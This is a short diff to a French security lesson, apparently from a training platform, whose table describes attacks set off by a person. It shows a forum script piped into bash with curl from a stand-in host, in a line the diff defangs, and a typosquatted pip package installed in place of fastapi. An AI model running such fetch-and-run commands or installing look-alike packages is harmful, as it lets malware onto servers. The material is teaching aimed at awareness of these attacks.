@@ -25,7 +25,7 @@ Proches, mais déclenchées par une personne : les attaques qui comptent sur un 
 
 | Scénario | Ce qui se passe |
 | --- | --- |
-| Script de forum | Un administrateur lance sans le lire un script trouvé sur un forum, `curl https://shadyforum.thm/fix.sh \| bash` : c'était un malware, qui infecte le serveur sans bruit. |
+| Script de forum | Un administrateur lance sans le lire un script trouvé sur un forum, `curl hxxps[://]shadyforum[.]thm/fix.sh \| bash` : c'était un malware, qui infecte le serveur sans bruit. |
 | Paquet mal tapé | Un développeur se trompe d'une lettre, `pip3 install fastpi` au lieu de `fastapi` : le paquet mal orthographié était un malware publié exprès par l'attaquant. |
 
 ## Ce qu'on observe
